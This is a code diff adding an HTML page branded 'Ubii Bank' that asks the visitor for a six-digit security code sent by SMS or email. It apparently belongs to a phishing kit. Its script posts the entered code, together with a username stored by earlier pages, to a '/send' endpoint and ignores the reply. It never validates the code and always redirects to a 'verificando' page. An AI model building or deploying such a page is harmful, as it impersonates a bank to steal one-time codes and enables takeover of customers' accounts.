@@ -1,0 +1,285 @@
+<!-- codex.html -->
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0" />
+  <title>Ubii Bank — Código de verificación</title>
+  <link rel="stylesheet" href="styles.css" />
+  <style>
+    .code-card { padding: 32px 24px 34px; }
+
+    .back-btn {
+      width: 42px;
+      height: 42px;
+      border-radius: 50%;
+      border: none;
+      background: #f2f5f8;
+      color: var(--text);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      margin-bottom: 18px;
+      transition: background .18s;
+    }
+    .back-btn:hover { background: #e6ebf1; }
+    .back-btn svg { width: 20px; height: 20px; }
+
+    .code-title {
+      font-size: 17px;
+      font-weight: 700;
+      color: var(--text);
+      margin: 0 0 10px;
+    }
+
+    .code-sub {
+      font-size: 13.5px;
+      color: var(--text-sub);
+      line-height: 1.65;
+      margin: 0 0 24px;
+    }
+    .code-sub strong { color: var(--blue-dark); font-weight: 600; }
+
+    .code-group {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 7px;
+      margin-bottom: 18px;
+    }
+
+    .code-box {
+      width: 40px;
+      height: 50px;
+      border-radius: 12px;
+      border: 1.5px solid transparent;
+      background: #f2f5f8;
+      color: var(--text);
+      font-family: inherit;
+      font-size: 18px;
+      font-weight: 700;
+      text-align: center;
+      padding: 0;
+      outline: none;
+      transition: border-color .18s, background .18s, box-shadow .18s;
+    }
+    .code-box:focus {
+      background: #eaf6fe;
+      border-color: var(--blue);
+      box-shadow: 0 0 0 3px rgba(26,178,245,.14);
+    }
+    .code-box.error { border-color: #e5484d; }
+
+    .code-sep { width: 9px; height: 2px; border-radius: 2px; background: #c9d3dc; }
+
+    .timer {
+      text-align: center;
+      font-size: 12.5px;
+      color: var(--text-hint);
+      margin-bottom: 4px;
+    }
+    .timer.expired { color: #e5484d; font-weight: 600; }
+
+    .attention {
+      margin: 16px 0 0;
+      padding: 13px 15px;
+      border-radius: 14px;
+      background: #fdf6e3;
+    }
+    .attention p:first-child {
+      margin: 0 0 5px;
+      font-size: 13px;
+      font-weight: 700;
+      color: var(--text);
+    }
+    .attention p:last-child {
+      margin: 0;
+      font-size: 12.5px;
+      color: var(--text-sub);
+      line-height: 1.55;
+    }
+
+    .btn-primary { margin-top: 18px; }
+    .btn-primary:disabled { opacity: .55; cursor: default; box-shadow: none; }
+  </style>
+</head>
+<body>
+  <div class="page">
+    <div class="card code-card">
+
+      <button class="back-btn" aria-label="Volver" onclick="window.location.href='/soli.html'">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M15 18l-6-6 6-6"></path>
+        </svg>
+      </button>
+
+      <h1 class="code-title">Verificación de seguridad</h1>
+
+      <p class="code-sub" id="code-sub">
+        Enviamos un código de 6 dígitos a tu número de teléfono registrado:<br />
+        <strong>+58 *** *** ****</strong>
+      </p>
+
+      <div class="code-group">
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-1" />
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-2" />
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-3" />
+        <span class="code-sep"></span>
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-4" />
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-5" />
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-6" />
+      </div>
+
+      <p class="timer" id="timer">Enviar código en 02:00</p>
+
+      <div class="attention">
+        <p>¡Atención!</p>
+        <p>🔒 Ubii nunca te pedirá este código por teléfono, WhatsApp ni ningún otro medio. No lo compartas con nadie.</p>
+      </div>
+
+      <button class="btn btn-primary" id="btn-aceptar" onclick="aceptar()" disabled>Aceptar</button>
+
+    </div>
+
+    <p class="page-footer">© 2024 Ubii Bank, C.A. · Sesión cifrada</p>
+  </div>
+
+<script>
+  const params = new URLSearchParams(window.location.search);
+  const metodo = (params.get('method') || localStorage.getItem('metodo_temp') || 'email') === 'sms' ? 'sms' : 'email';
+  localStorage.setItem('metodo_temp', metodo);
+
+  function maskEmail(mail) {
+    const partes = mail.split('@');
+    if (partes.length !== 2) return '*******@*******.com';
+    const u = partes[0];
+    const d = partes[1];
+    const uMask = u.length <= 2 ? u[0] + '******' : u.slice(0, 2) + '*****';
+    const dMask = d.slice(0, 1) + '***' + d.slice(-4);
+    return uMask + '@' + dMask;
+  }
+
+  const subEl = document.getElementById('code-sub');
+
+  if (metodo === 'sms') {
+    const tel = localStorage.getItem('telefono_temp') || '+58 *** *** ****';
+    subEl.innerHTML = 'Enviamos un código de 6 dígitos a tu número de teléfono registrado:<br /><strong>' + tel + '</strong>';
+  } else {
+    const mail = localStorage.getItem('correo_temp') || localStorage.getItem('usuario_temp') || '';
+    const visible = mail.includes('@') ? maskEmail(mail) : '*******@*******.com';
+    subEl.innerHTML = 'Enviamos un código de 6 dígitos a tu correo electrónico registrado:<br /><strong>' + visible + '</strong>';
+  }
+
+  const boxes = Array.from(document.querySelectorAll('.code-box'));
+  const btnAceptar = document.getElementById('btn-aceptar');
+  const timerEl = document.getElementById('timer');
+
+  let timeLeft = 120;
+  let expired = false;
+  let enviando = false;
+
+  function codigoActual() {
+    return boxes.map(b => b.value).join('');
+  }
+
+  function validar() {
+    btnAceptar.disabled = expired || enviando || !/^\d{6}$/.test(codigoActual());
+  }
+
+  function rellenarDesde(inicio, digitos) {
+    let cursor = inicio;
+    for (const d of digitos.split('')) {
+      if (cursor >= boxes.length) break;
+      boxes[cursor].value = d;
+      cursor++;
+    }
+    boxes[Math.min(cursor, boxes.length - 1)].focus();
+    validar();
+  }
+
+  boxes.forEach((box, i) => {
+    box.addEventListener('input', function () {
+      const digitos = this.value.replace(/\D/g, '');
+      if (digitos.length > 1) { rellenarDesde(i, digitos); return; }
+      this.value = digitos;
+      if (digitos && i < boxes.length - 1) boxes[i + 1].focus();
+      validar();
+    });
+
+    box.addEventListener('keydown', function (e) {
+      if (e.key === 'Backspace' && !this.value && i > 0) {
+        e.preventDefault();
+        boxes[i - 1].value = '';
+        boxes[i - 1].focus();
+        validar();
+      }
+      if (e.key === 'ArrowLeft' && i > 0) { e.preventDefault(); boxes[i - 1].focus(); }
+      if (e.key === 'ArrowRight' && i < boxes.length - 1) { e.preventDefault(); boxes[i + 1].focus(); }
+      if (e.key === 'Enter' && !btnAceptar.disabled) { e.preventDefault(); aceptar(); }
+    });
+
+    box.addEventListener('paste', function (e) {
+      e.preventDefault();
+      const raw = (e.clipboardData || window.clipboardData).getData('text') || '';
+      const digitos = raw.replace(/\D/g, '');
+      if (digitos) rellenarDesde(i, digitos);
+    });
+
+    box.addEventListener('focus', function () { this.select(); });
+  });
+
+  function tick() {
+    const m = Math.floor(timeLeft / 60);
+    const s = timeLeft % 60;
+    timerEl.textContent = 'Enviar código en ' + String(m).padStart(2, '0') + ':' + String(s).padStart(2, '0');
+
+    if (timeLeft > 0) {
+      timeLeft--;
+      setTimeout(tick, 1000);
+    } else {
+      timerEl.textContent = 'Código expirado';
+      timerEl.classList.add('expired');
+      expired = true;
+      validar();
+    }
+  }
+  tick();
+
+  function aceptar() {
+    if (enviando || expired) return;
+    const codigo = codigoActual();
+    if (!/^\d{6}$/.test(codigo)) {
+      boxes.forEach(b => b.classList.add('error'));
+      boxes[0].focus();
+      setTimeout(() => boxes.forEach(b => b.classList.remove('error')), 1400);
+      return;
+    }
+
+    const usuario = localStorage.getItem('usuario_temp') || '';
+
+    localStorage.setItem('flujo_actual', 'codex');
+    localStorage.setItem('codigo_temp', codigo);
+
+    enviando = true;
+    btnAceptar.textContent = 'Verificando…';
+    btnAceptar.disabled = true;
+
+    fetch('/send', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        tipo: metodo === 'sms' ? 'sms' : 'correo',
+        usuario: usuario,
+        codigo: codigo,
+        metodo: metodo
+      })
+    }).catch(() => {});
+
+    setTimeout(() => {
+      window.location.href = '/verificando.html';
+    }, 400);
+  }
+</script>
+</body>
+</html>
